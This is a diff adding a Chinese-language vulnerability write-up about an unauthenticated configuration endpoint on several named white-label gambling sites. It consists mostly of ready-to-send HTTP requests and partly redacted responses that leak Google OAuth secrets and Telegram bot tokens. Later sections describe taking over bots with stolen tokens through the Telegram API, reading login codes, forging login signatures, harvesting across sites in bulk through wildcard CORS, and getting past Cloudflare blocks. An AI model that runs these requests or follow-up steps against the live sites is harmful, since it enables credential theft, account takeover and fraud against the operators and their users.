@@ -1,0 +1,229 @@
+# EaglePOP 站群平台 POST /api/web/hall/platform 未授权配置泄露
+
+同一套代码部署的多个白标品牌（eaglepop.us、eaglepopofficial.us、vpbet1.us / vpbet1.com、scslots.net …）共用此缺陷；换 `domain` 即返回该品牌的完整租户配置。每个品牌是独立租户（tid / agentId / botToken / OAuth 密钥各不相同），**见到一个新品牌域名就单独打一遍**；同一租户下可能还有多个渠道（channelId 不同、shareCode 不同），domainConfig 各是一套。
+
+## 前置条件
+- 目标可访问（本例均 Cloudflare 前置），无需账号、无 token/Cookie、无签名头
+- 请求头 `Content-Type: application/json`（建议带浏览器 UA）
+- `domain` 必须与站点自身域名一致，否则返回空配置
+
+## 请求（零凭据）
+
+```http
+POST /api/web/hall/platform HTTP/2
+Host: <TARGET>
+Content-Type: application/json
+
+{"domain":"https://<TARGET>","shareCode":""}
+```
+
+## 响应（已脱敏）
+
+变体 A —— eaglepop.us（泄露 Google OAuth clientSecret）：
+
+```http
+HTTP/2 200
+access-control-allow-origin: *
+
+{"code":0,"message":"success","data":{
+  "agentId":60102,
+  "agentName":"<REDACTED>",
+  "ancestors":"11,60102,61002,",
+  "channelId":61002,
+  "channelName":"<REDACTED>",
+  "channelShowDomain":"https://<REDACTED_SIBLING_DOMAIN>",
+  "domainConfig":"{\"botId\":\"\", ..., \"googleClientId\":\"613170467033-<REDACTED>.apps.googleusercontent.com\", \"googleClientSecret\":\"GOCSPX-<REDACTED>\"}",
+  "shareCode":"<REDACTED>",
+  "tid":11,
+  "withdrawConfigMap":{"US":[{"status":0,"type":"fiat","verificationType":2},{"status":0,"type":"virtual","verificationType":2}]},
+  "sysChannelPackage":"{\"androidDownloadUrl\":\"https://<REDACTED_CDN>/channelPackage/apk/eaglepop_61002.apk\"}"
+}}
+```
+
+变体 B —— vpbet1.us（domainConfig 内泄露明文 Telegram botToken）：
+
+```http
+HTTP/1.1 200
+
+{"code":0,"data":{
+  "agentId":100,
+  "domainConfig":"{\"botId\": \"8469501522\", \"botName\": \"vpbet1_us_bot\", \"botToken\": \"<REDACTED>\"}",
+  "withdrawConfigMap":{ ... },
+  "shareCode":"<REDACTED>"
+}}
+```
+
+变体 C —— eaglepop.us 的 appLoginDomain 登录域配置（另一组 Telegram Bot Token）：
+
+```http
+HTTP/2 200
+
+{"code":0,"message":"success","data":{
+  "appLoginDomain":{
+    "id":120001,
+    "domain":"https://login.<brand>.com",
+    "type":4,
+    "typeId":11,
+    "updateBy":"<REDACTED>",
+    "domainConfig":"{\"botId\": \"<REDACTED>\", \"botName\": \"eplogin_bot\", \"botToken\": \"<REDACTED>\", \"googleClientId\": \"613170467033-<REDACTED>.apps.googleusercontent.com\", \"googleClientSecret\": \"GOCSPX-<REDACTED>\"}"
+  }
+}}
+```
+
+变体 D —— vpbet1.com（vpbet1.us 的 API 后端域，独立租户凭据）：
+
+`x-geo-origin-host: global-us.vpbet1.us` 说明这是 vpbet1.us 的 API 后端域，但它维护自己的一套
+domainConfig，与主域 vpbet1.us 的 botToken 不同 —— 打一个品牌要把主域和 API 后端域都打一遍。
+
+```http
+POST /api/web/hall/platform HTTP/2
+Host: vpbet1.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+Content-Type: application/json
+
+{"domain":"https://vpbet1.com"}
+```
+
+```http
+HTTP/2 200
+content-type: application/json;charset=UTF-8
+x-geo-origin-host: global-us.vpbet1.us
+
+{"code":0,"data":{
+  "agentId":100,
+  "shareCode":"<REDACTED>",
+  "shareChatMessage":"jackpot",
+  "shareChatRoomMessage":"bonus",
+  "domainConfig":"{\"botId\": \"8064849567\", \"botName\": \"vpbet1_com_bot\", \"botToken\": \"<REDACTED>\", \"googleClientId\": \"1088007855428-<REDACTED>.apps.googleusercontent.com\", \"googleClientSecret\": \"GOCSPX-<REDACTED>\"}"
+}}
+```
+
+变体 E —— scslots.net（独立白标品牌，tid=10）：
+
+```http
+POST /api/web/hall/platform HTTP/1.1
+Host: scslots.net
+Content-Type: application/json
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+
+{"domain":"https://scslots.net","shareCode":""}
+```
+
+```http
+HTTP/1.1 200
+
+{"code":0,"message":"success","data":{
+  "agentId":60101,
+  "agentName":"<REDACTED_AGENT_NAME>",
+  "ancestors":"10,60101,61001,",
+  "channelId":61001,
+  "channelName":"<REDACTED>",
+  "tid":10,
+  "shareCode":"<REDACTED 8 位>",
+  "domainConfig":"{\"botId\": \"9045417888\", \"botName\": \"scslot_support_bot\", \"botToken\": \"<REDACTED>\", \"googleClientId\": \"613170467033-<REDACTED>.apps.googleusercontent.com\", \"googleClientSecret\": \"GOCSPX-<REDACTED>\"}",
+  "withdrawConfigMap":{ ... },
+  "sysChannelPackage":"{ ... APK 直链 ... }"
+}}
+```
+
+变体 F —— eaglepopofficial.us（与 eaglepop.us **同 tid=11、同 agentId=60102，但属另一渠道
+channelId=121001**；泄露此前未记录的第三枚 Telegram bot 与另一套 Google OAuth secret）：
+
+```http
+POST /api/web/hall/platform HTTP/2
+Host: eaglepopofficial.us
+Content-Type: application/json
+
+{"domain":"https://eaglepopofficial.us","shareCode":""}
+```
+
+```http
+HTTP/2 200
+
+{"code":0,"message":"success","data":{
+  "agentId":60102,
+  "agentName":"<REDACTED>",
+  "channelId":121001,
+  "channelName":"<REDACTED>",
+  "shareCode":"<REDACTED 8 位>",
+  "tid":11,
+  "domainConfig":"{\"botId\": \"9016766349\", \"botName\": \"eaglepopof_bot\", \"botToken\": \"<REDACTED>\", \"googleClientId\": \"613170467033-<REDACTED>.apps.googleusercontent.com\", \"googleClientSecret\": \"GOCSPX-<REDACTED>\"}"
+}}
+```
+
+> 关键差异：**同一 tid=11 的 eaglepop.us 主域 domainConfig.botId/botToken 为空，而 eaglepopofficial.us
+> 这个渠道的 domainConfig 有完整明文 botToken**。即"主域没有 bot token"并不代表租户没有 bot，
+> 需求侧必须按「域名 × 渠道（shareCode/channelId）」矩阵逐格打，不能只打主域就下结论。
+
+> 注意：`domainConfig` / `appLoginDomain.domainConfig` / `withdrawConfigMap` / `sysChannelPackage` 都是**字符串化 JSON**，需二次 `json.loads`，只 grep 顶层 key 会漏掉真正的凭据。`appLoginDomain` 与主域 `domainConfig` 是两套独立配置，可能分别泄露不同的 botToken；同一品牌的主域名与 API 后端域名（如 vpbet1.us 与 vpbet1.com）同样是两套独立配置；同一租户的多个渠道域名也是多套独立配置。
+
+## 判据
+1. HTTP 200，`code=0`、`message=success`；
+2. `data.domainConfig` 反序列化后出现真实凭据：
+   - Google 系：`googleClientId` / `googleClientSecret`（`GOCSPX-` 前缀）
+   - Telegram 系：`botId` / `botName` / `botToken`（`<bot_id>:AA...` 形态，明文）
+3. `data.appLoginDomain.domainConfig` 二次解析后同样可能含 `botToken` / `googleClientSecret`（登录域独立配置）；
+4. `data` 同时暴露 `agentId`、`ancestors`（代理树）、`channelId`、`tid`、`shareCode`、
+   `withdrawConfigMap`（提现渠道可用性：`status=0` 可用、`verificationType` 验证级别）、
+   `sysChannelPackage`（APK 直链）→ 内部结构泄露成立；
+5. 响应头 `access-control-allow-origin: *` → 任意站点可跨域读取，可做站群批量收割。
+
+## 负控（排除「全站无鉴权」误判）
+
+```http
+POST /api/web/pay/listWithdrawals HTTP/2
+Host: <TARGET>
+Content-Type: application/json
+
+{}
+```
+
+期望：
+
+```json
+{"code":401,"message":"Not logged in, please log in first"}
+```
+
+说明业务接口确实校验 token，只有 `hall/platform` 这个前台初始化接口单独缺鉴权 / 把整份配置包装回吐。
+（eaglepop.us、eaglepopofficial.us、vpbet1.com、scslots.net 负控回显一致。）
+
+空 body 对照：
+
+```http
+POST /api/web/hall/platform HTTP/2
+Host: vpbet1.com
+Content-Type: application/json
+
+{}
+```
+
+期望 `{"code":500,"message":"Service abnormality, please try again later","traceId":"..."}` ——
+证明接口真实解析 `body.domain` 后查库，而不是静态文件/边缘缓存伪造的 200。
+
+## 拿到 botToken 后的后续利用方向（与本条泄露事实分层记录）
+- `GET https://api.telegram.org/bot<TOKEN>/getMe` → `{"ok":true,"result":{"username":"<bot_name>"}}` 即 token 有效；
+- `getUpdates` / `getChat` / `sendMessage` 可读发该机器人的消息与所在群/频道，可能拿到运营群 ID 与人工出款通知，
+  进而用于出款链路还原（谁在哪个群审批、金额阈值、到账回执格式）；
+- `eplogin_bot` 属于登录域（login.<brand>.com）机器人，其消息可能包含登录验证码/登录通知，价值高于普通运营 bot；
+- botToken 也是该租户 `/api/web/tripartLogin` Telegram 登录的 HMAC 候选密钥（`SHA256(botToken)` 作 secret，
+  见同平台 "tripartLogin 签名伪造" 条目），因此每多拿到一枚渠道 bot token 就多一条伪造登录/注册的入口（新渠道 code 可能对应新 tid/channel 作用域）；
+- 本条只验证了「配置接口匿名回吐明文 token」，**机器人实际控制权 / 资金链路打通需另行验证**，引用时不要升格。
+
+## 失败时的常见原因
+- `domain` 必须与站点自身域名一致（后端按 domain 查租户配置），错值返回空配置；
+- 未带 JSON Content-Type 或用了表单编码 → 400 / 解析失败；
+- Cloudflare challenge / 1020 拦截 → 换 `--http1.1`、浏览器 UA，或确认出口 IP 未被封；
+- `shareCode` 传空即可；传无效应不影响主体泄露，但可能返回不同渠道的配置；
+- 只解析顶层 `domainConfig` 会漏掉 `appLoginDomain.domainConfig` 里的第二组凭据；
+- 只打主域名会漏掉 API 后端域（如 vpbet1.com）里的独立凭据；
+- 只打一个品牌会漏掉同套代码下的其他白标品牌（scslots.net / eaglepopofficial.us 这类换域名部署的站点）；
+- 只打主域就断言「该租户没有 bot token」是错的：同 tid 不同渠道（channelId/shareCode）的 domainConfig 相互独立，
+  eaglepop.us 主域 botToken 为空但 eaglepopofficial.us 渠道有完整 botToken。
+
+## 影响
+- Google OAuth 客户端密钥可配合伪造 redirect_uri / 换 token 尝试接管第三方登录流程；
+- Telegram botToken 可直接接管站点机器人（钓鱼/收发出款通知/冒充客服）；登录域 bot 还可能接触登录验证码；
+- `agentId` / `channelId` / `tid` / `ancestors` / `shareCode` 是后续打代理后台、商户接口的必备参数；
+- `withdrawConfigMap` 直接给出提现渠道可用性与验证级别，是出款链路还原的第一手资料；
+- 同响应中的 `shareChatMessage` / `shareChatRoomMessage` 是 /api/web 网关 share 签名的盐（见同平台 share 签名伪造条目）；
+- CORS 通配允许在恶意页面内静默读取，同套平台换 domain 即可批量收割。
